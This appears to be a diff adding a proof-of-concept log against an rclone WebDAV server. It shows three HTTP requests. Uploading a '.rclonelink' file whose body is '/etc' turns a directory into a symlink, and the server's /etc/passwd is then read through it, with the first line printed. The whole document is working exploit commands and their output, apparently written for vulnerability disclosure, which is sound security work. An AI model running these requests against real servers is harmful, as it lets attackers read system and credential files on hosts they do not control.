@@ -1,0 +1,17 @@
+== 1. Create an empty directory /poc1062645 (expect 201)
+
+> -X MKCOL http://127.0.0.1:8095/poc1062645
+Created
+[HTTP 201]
+
+== 2. Upload /poc1062645.rclonelink with body /etc (expect 201). rclone replaces the directory with a symlink.
+
+> -X PUT --data-binary /etc http://127.0.0.1:8095/poc1062645.rclonelink
+Created
+[HTTP 201]
+
+== 3. Read /etc/passwd of the server host through /poc1062645/ (expect 200; first line shown)
+
+> GET http://127.0.0.1:8095/poc1062645/passwd
+root:x:0:0:root:/root:/bin/sh
+[HTTP 200, 743 bytes]
